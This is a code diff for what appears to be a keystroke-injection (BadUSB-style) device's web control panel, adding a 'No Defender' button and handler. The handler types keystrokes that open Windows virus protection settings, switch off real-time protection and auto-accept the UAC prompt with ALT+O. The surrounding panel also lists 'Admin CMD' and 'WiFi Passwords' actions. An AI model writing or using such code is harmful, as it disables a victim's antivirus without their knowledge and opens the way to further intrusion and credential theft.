@@ -278,6 +278,7 @@ Combos: <code>[WIN+R]</code> <code>[CTRL+C]</code> <code>[ALT+F4]</code> <code>[
 <a class="b d" href="/shortcut?action=admin"><span class="i">&#9876;</span><span class="l">Admin CMD</span></a>
 <a class="b d" href="/shortcut?action=wifi"><span class="i">&#128272;</span><span class="l">WiFi Passwords</span></a>
 <a class="b d" href="/shortcut?action=screenshot"><span class="i">&#128247;</span><span class="l">Screenshot</span></a>
+<a class="b d" href="/shortcut?action=nodefender"><span class="i">&#128737;</span><span class="l">No Defender</span></a>
 </div></div>
 <div class="pn" id="th">
 <div class="g t">
@@ -428,6 +429,24 @@ def shortcut(request: Request):
         # ALT+O = "Oui" sur le popup UAC en francais
         time.sleep(1.5)
         press(Keycode.ALT, Keycode.O)
+
+    elif action == "nodefender":
+        press(Keycode.CONTROL, Keycode.ESCAPE)
+        time.sleep(1)
+        layout.write("virus protection")
+        time.sleep(1)
+        press(Keycode.ENTER)
+        time.sleep(2)
+        for _ in range(4):
+            press(Keycode.TAB)
+            time.sleep(0.1)
+        press(Keycode.ENTER)
+        time.sleep(1)
+        press(Keycode.SPACE)
+        time.sleep(1.5)
+        press(Keycode.ALT, Keycode.O)
+        time.sleep(0.5)
+        press(Keycode.ALT, Keycode.F4)
 
     elif action == "wallpaper":
         file = request.query_params.get("file", "")
